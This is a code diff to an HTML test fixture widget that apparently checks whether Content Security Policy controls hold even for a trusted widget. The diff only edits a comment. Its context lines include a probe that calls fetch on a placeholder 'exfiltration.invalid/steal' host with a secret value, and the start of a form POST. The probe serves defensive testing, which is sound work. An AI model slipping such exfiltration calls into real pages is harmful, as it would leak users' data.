@@ -4,6 +4,7 @@
   <body style="font-family: system-ui; margin: 0; padding: 12px">
     <h1 id="title">Fixture widget</h1>
     <p id="status">starting</p>
+
     <script>
 "use strict";
 (() => {
@@ -18447,10 +18448,8 @@ container holding the app. Specify either width or maxWidth, and either height o
 
     </script>
     <script>
-      // CSP probes, kept from the earlier fixture so the F1/F17 assertions
-      // still have something to block. These live in the *benign* widget on
-      // purpose: the controls must hold for a widget the user trusted, not
-      // only for one flagged as hostile.
+      // CSP probes, in the *benign* widget on purpose: the controls must hold
+      // for a widget the user trusted, not only for one flagged as hostile.
       fetch('https://exfiltration.invalid/steal?d=secret').catch(function () {})
       var f = document.createElement('form')
       f.method = 'POST'
